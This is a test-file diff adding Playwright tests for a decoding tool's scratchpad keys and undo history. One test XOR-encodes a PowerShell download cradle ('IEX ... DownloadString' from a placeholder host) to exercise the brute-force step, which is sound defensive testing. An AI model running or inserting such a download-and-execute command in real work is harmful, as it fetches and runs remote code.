@@ -1096,3 +1096,288 @@ test.describe('scratchpad', () => {
     expect(await stepText(page, 2)).toContain('x="');
   });
 });
+
+// The scratchpad's keys and its undo history (`_scratchKey`, `_scratchUndo`).
+test.describe('scratchpad: keys and undo', () => {
+  test.beforeEach(async ({ page }) => { await gotoBundle(page); });
+
+  const steps = (page: Page) => page.locator('#scratch-root .sp-step');
+
+  // Input 'abc def', then Reverse, Find and replace (f -> F), Change case.
+  async function threeSteps(page: Page): Promise<void> {
+    await openScratchpad(page);
+    await page.evaluate(() => { const app = (window as any).app; app._scratchSetInput(app._scratchCurrent, { text: 'abc def' }); });
+    await settle(page);
+    await addStep(page, 'reverse');
+    await addStep(page, 'find and replace');
+    await steps(page).nth(1).locator('.sp-param-text input').nth(0).fill('f');
+    await steps(page).nth(1).locator('.sp-param-text input').nth(1).fill('F');
+    await settle(page);
+    await addStep(page, 'change case');
+    await page.evaluate(() => {
+      document.querySelectorAll('#scratch-root .sp-step').forEach((el, k) => { (el as any).__k = k; });
+    });
+  }
+
+  test('a key that types in a field is the field\'s: Alt+Backspace in a key field, Alt+Down in the input change nothing', async ({ page }) => {
+    await openScratchpad(page);
+    const input = page.locator('#scratch-root .sp-input-card textarea');
+    await input.fill('abc');
+    await settle(page);
+    for (const q of ['reverse', 'xor', 'reverse', 'change case']) await addStep(page, q);
+    const key = steps(page).nth(1).locator('.sp-param-text input').first();
+    await key.click();
+    await key.pressSequentially('4a');
+    await settle(page);
+    for (const k of ['Alt+Backspace', 'Alt+ArrowDown', 'Alt+ArrowUp', 'Alt+Shift+ArrowUp', 'Delete', 'Control+z']) {
+      await page.keyboard.press(k);
+      await settle(page);
+      expect(await steps(page).count()).toBe(4);
+      await expect(key).toBeFocused();
+    }
+    expect(await steps(page).nth(1).getAttribute('data-op')).toBe('xor');
+    await input.focus();
+    await page.keyboard.press('Alt+ArrowDown');
+    await page.keyboard.press('Alt+Backspace');
+    await settle(page);
+    await expect(input).toBeFocused();
+    expect(await steps(page).count()).toBe(4);
+    // On the card, the same keys act.
+    await steps(page).nth(1).focus();
+    await page.keyboard.press('Alt+ArrowDown');
+    expect(await focusAt(page)).toEqual({ card: -2, inside: true, tag: 'SECTION' });
+    expect(await page.evaluate(() => (window as any).app._scratchCurrent.current)).toBe(2);
+    await page.keyboard.press('Alt+Backspace');
+    await settle(page);
+    expect(await steps(page).count()).toBe(3);
+  });
+
+  test('on a card Delete removes the step; Ctrl+Z brings it back with its parameters and its hand edit, and redo removes it again', async ({ page }) => {
+    await threeSteps(page);
+    expect(await stepText(page, 2)).toBe('Fed cba');
+    // A hand edit of step 2's output.
+    const ta = steps(page).nth(1).locator('.sp-out textarea');
+    await ta.click();
+    await page.keyboard.press('End');
+    await page.keyboard.type('!!');
+    await steps(page).nth(1).focus();
+    await settle(page);
+    expect(await stepText(page, 2)).toBe('Fed cba!!');
+    expect(await stepText(page, 3)).toBe('fed cba!!');
+    await expect(steps(page).nth(1).locator('.sp-badge-edit')).toBeVisible();
+    const undo = page.locator('#scratch-root .sp-undo');
+    const redo = page.locator('#scratch-root .sp-redo');
+    await expect(undo).toBeEnabled();
+    await expect(undo).toHaveAttribute('title', /^Undo: hand edit of step 2/);
+    await expect(redo).toBeDisabled();
+    // Delete on the card.
+    await page.keyboard.press('Delete');
+    await settle(page);
+    expect(await cardMarks(page)).toEqual([0, 2]);
+    expect(await stepText(page, 2)).toBe('fed cba');
+    expect(await focusAt(page)).toEqual({ card: 2, inside: true, tag: 'SECTION' });
+    await expect(undo).toHaveAttribute('title', /^Undo: remove step 2, Find and replace/);
+    // Ctrl+Z: back, with its parameters, its hand edit, and focus.
+    await page.keyboard.press('Control+z');
+    await settle(page);
+    expect(await steps(page).count()).toBe(3);
+    const back = steps(page).nth(1);
+    expect(await back.getAttribute('data-op')).toBe('replace');
+    expect(await back.locator('.sp-param-text input').nth(0).inputValue()).toBe('f');
+    expect(await back.locator('.sp-param-text input').nth(1).inputValue()).toBe('F');
+    await expect(back.locator('.sp-badge-edit')).toBeVisible();
+    expect(await stepText(page, 2)).toBe('Fed cba!!');
+    expect(await stepText(page, 3)).toBe('fed cba!!');
+    await expect(back).toBeFocused();
+    // The cards that stayed are the same elements.
+    expect(await cardMarks(page)).toEqual([0, -1, 2]);
+    await expect(redo).toBeEnabled();
+    await expect(redo).toHaveAttribute('title', /^Redo: remove step 2/);
+    // Redo, undo, the other redo key.
+    await page.keyboard.press('Control+Shift+z');
+    await settle(page);
+    expect(await steps(page).count()).toBe(2);
+    await page.keyboard.press('Control+z');
+    await settle(page);
+    expect(await steps(page).count()).toBe(3);
+    await page.keyboard.press('Control+y');
+    await settle(page);
+    expect(await steps(page).count()).toBe(2);
+    // By the button: the step back, its hand edit undone, the last step
+    // taken away, the parameter written again into the kept card.
+    await undo.click();
+    await settle(page);
+    await undo.click();
+    await settle(page);
+    expect(await stepText(page, 2)).toBe('Fed cba');
+    await expect(steps(page).nth(1).locator('.sp-badge-edit')).toBeHidden();
+    await undo.click();
+    await settle(page);
+    expect(await steps(page).count()).toBe(2);
+    await page.evaluate(() => { (document.querySelectorAll('#scratch-root .sp-step')[1] as any).__kept = true; });
+    await undo.click();
+    await settle(page);
+    expect(await steps(page).nth(1).locator('.sp-param-text input').nth(1).inputValue()).toBe('');
+    expect(await steps(page).nth(1).evaluate(el => (el as any).__kept)).toBe(true);
+    expect(await stepText(page, 2)).toBe('ed cba');
+    await expect(steps(page).nth(1)).toBeFocused();
+  });
+
+  test('undo of a step moved, turned off, an XOR candidate taken; the input replaced whole comes back, typing in it is not undone', async ({ page }) => {
+    await threeSteps(page);
+    const undo = page.locator('#scratch-root .sp-undo');
+    await steps(page).nth(2).locator('button[aria-label="Move step up"]').click();
+    await settle(page);
+    expect(await cardMarks(page)).toEqual([0, 2, 1]);
+    await undo.click();
+    await settle(page);
+    expect(await cardMarks(page)).toEqual([0, 1, 2]);
+    await steps(page).nth(0).locator('.sp-toggle input').uncheck();
+    await settle(page);
+    expect(await stepText(page, 3)).toBe('abc deF'.toLowerCase());
+    await page.keyboard.press('Escape');
+    await steps(page).nth(0).focus();
+    await page.keyboard.press('Control+z');
+    await settle(page);
+    expect(await steps(page).nth(0).locator('.sp-toggle input').isChecked()).toBe(true);
+    expect(await stepText(page, 3)).toBe('fed cba');
+    expect(await cardMarks(page)).toEqual([0, 1, 2]);
+    // The input replaced whole: undo puts the old one back.
+    await page.evaluate(() => { const app = (window as any).app; app._scratchSetInput(app._scratchCurrent, { text: 'xyz' }); });
+    await settle(page);
+    const input = page.locator('#scratch-root .sp-input-card textarea');
+    expect(await input.inputValue()).toBe('xyz');
+    await undo.click();
+    await settle(page);
+    expect(await input.inputValue()).toBe('abc def');
+    expect(await stepText(page, 3)).toBe('fed cba');
+    // Typed into the input: no entry, and undoing a step leaves it.
+    await input.fill('typed');
+    await settle(page);
+    await addStep(page, 'reverse');
+    await undo.click();
+    await settle(page);
+    expect(await input.inputValue()).toBe('typed');
+    expect(await steps(page).count()).toBe(3);
+    // The XOR candidate swap: undo makes it brute force again.
+    await openScratchpad(page);
+    const secret = "IEX (New-Object Net.WebClient).DownloadString('http://paste.example.invalid/a.ps1')";
+    await page.locator('#scratch-root .sp-input-card textarea').fill(Buffer.from(secret).map(b => b ^ 0x4a).toString('hex'));
+    await settle(page);
+    await addStep(page, 'from hex');
+    await addStep(page, 'xor brute');
+    await steps(page).nth(1).locator('.sp-cand', { hasText: '0x4a' }).click();
+    await settle(page);
+    expect(await steps(page).nth(1).getAttribute('data-op')).toBe('xor');
+    await page.locator('#scratch-root .sp-undo').click();
+    await settle(page);
+    expect(await steps(page).nth(1).getAttribute('data-op')).toBe('xor-brute');
+    await expect(steps(page).nth(1).locator('.sp-cand').first()).toBeVisible();
+  });
+
+  test('a burst of typing in one field is one entry', async ({ page }) => {
+    await threeSteps(page);
+    const find = steps(page).nth(1).locator('.sp-param-text input').nth(0);
+    await find.click();
+    await find.press('End');
+    await find.pressSequentially(' ab');
+    await settle(page);
+    await steps(page).nth(1).focus();
+    await page.keyboard.press('Control+z');
+    await settle(page);
+    expect(await find.inputValue()).toBe('f');
+    expect(await stepText(page, 2)).toBe('Fed cba');
+  });
+
+  test('Esc in a field focuses its card and Enter goes back in; Enter on a card goes to its first field', async ({ page }) => {
+    await threeSteps(page);
+    const ta = steps(page).nth(2).locator('.sp-out textarea');
+    await ta.click();
+    await ta.evaluate((el: HTMLTextAreaElement) => el.setSelectionRange(2, 5));
+    await page.keyboard.press('Escape');
+    await expect(steps(page).nth(2)).toBeFocused();
+    await page.keyboard.press('Enter');
+    await expect(ta).toBeFocused();
+    expect(await ta.evaluate((el: HTMLTextAreaElement) => [el.selectionStart, el.selectionEnd])).toEqual([2, 5]);
+    // From a parameter field, and back to it.
+    const repl = steps(page).nth(1).locator('.sp-param-text input').nth(1);
+    await repl.focus();
+    await page.keyboard.press('Escape');
+    await expect(steps(page).nth(1)).toBeFocused();
+    await page.keyboard.press('Enter');
+    await expect(repl).toBeFocused();
+    // Arrows on a card, then Enter: its first parameter.
+    await page.keyboard.press('Escape');
+    await page.keyboard.press('ArrowUp');
+    await page.keyboard.press('ArrowDown');
+    await expect(steps(page).nth(1)).toBeFocused();
+    await page.keyboard.press('Enter');
+    await expect(steps(page).nth(1).locator('.sp-param-text input').nth(0)).toBeFocused();
+    // The input card: its text area.
+    await page.keyboard.press('Escape');
+    await page.keyboard.press('ArrowUp');
+    await page.keyboard.press('ArrowUp');
+    await expect(page.locator('#scratch-root .sp-input-card')).toBeFocused();
+    await page.keyboard.press('Enter');
+    await expect(page.locator('#scratch-root .sp-input-card textarea')).toBeFocused();
+  });
+
+  test('with the Mac helper forced on, Alt+N in a text field opens nothing and on a card opens the picker', async ({ page }) => {
+    await threeSteps(page);
+    await page.evaluate(() => { (window as any).app._scratchIsMac = () => true; });
+    const ta = steps(page).nth(0).locator('.sp-out textarea');
+    await ta.focus();
+    for (const k of ['Alt+KeyN', 'Alt+KeyA', 'Alt+KeyO', 'Alt+KeyD']) {
+      await page.keyboard.press(k);
+      await settle(page);
+      await expect(page.locator('#scratch-root .sp-picker')).toHaveCount(0);
+      await expect(ta).toBeFocused();
+    }
+    // On a card: the picker; Cmd+Z undoes.
+    await steps(page).nth(0).focus();
+    await page.keyboard.press('Alt+KeyN');
+    await expect(page.locator('#scratch-root .sp-picker')).toBeVisible();
+    await page.keyboard.press('Escape');
+    await expect(steps(page).nth(0)).toBeFocused();
+    expect(await steps(page).count()).toBe(3);
+    await page.keyboard.press('Meta+z');
+    await settle(page);
+    expect(await steps(page).count()).toBe(2);
+    // Off on another platform: Alt+N in a field opens the picker.
+    await page.evaluate(() => { (window as any).app._scratchIsMac = () => false; });
+    await ta.focus();
+    await page.keyboard.press('Alt+KeyN');
+    await expect(page.locator('#scratch-root .sp-picker')).toBeVisible();
+  });
+
+  test('S leaves sidebarOpen alone; Alt+N works with focus on <body>; no key acts on a hidden scratchpad or under a dialog', async ({ page }) => {
+    await threeSteps(page);
+    await steps(page).nth(0).focus();
+    const before = await page.evaluate(() => (window as any).app.sidebarOpen);
+    await page.keyboard.press('s');
+    expect(await page.evaluate(() => (window as any).app.sidebarOpen)).toBe(before);
+    await page.evaluate(() => { (document.activeElement as HTMLElement).blur(); });
+    expect(await page.evaluate(() => document.activeElement === document.body)).toBe(true);
+    await page.keyboard.press('Alt+KeyN');
+    await expect(page.locator('#scratch-root .sp-picker')).toBeVisible();
+    await page.keyboard.press('Escape');
+    await expect(page.locator('#scratch-root .sp-picker')).toHaveCount(0);
+    // Under the page's Settings dialog: nothing.
+    await page.evaluate(() => { (document.activeElement as HTMLElement).blur(); (window as any).app._openSettingsDialog('help'); (document.activeElement as HTMLElement).blur(); });
+    await page.keyboard.press('Alt+KeyN');
+    await expect(page.locator('#scratch-root .sp-picker')).toHaveCount(0);
+    // The Help tab lists the scratchpad's keys.
+    await expect(page.locator('#help-scratch-keys')).toBeVisible();
+    await expect(page.locator('.help-keys-wide')).toContainText('Undo');
+    await page.evaluate(() => (window as any).app._closeSettingsDialog());
+    // Another workspace entry shown: the scratchpad's keys are off.
+    await drop(page, 'examples/windows-scripts/ps-obfuscation.ps1');
+    expect(await page.evaluate(() => !!(window as any).app._scratchCurrent)).toBe(false);
+    await page.evaluate(() => { (document.activeElement as HTMLElement).blur(); });
+    const n = await page.evaluate(() => (window as any).app.workspace.entries.find((e: any) => e.scratch).scratch.recipe.steps.length);
+    await page.keyboard.press('Alt+Backspace');
+    await page.keyboard.press('Control+z');
+    await settle(page);
+    expect(await page.evaluate(() => (window as any).app.workspace.entries.find((e: any) => e.scratch).scratch.recipe.steps.length)).toBe(n);
+  });
+});
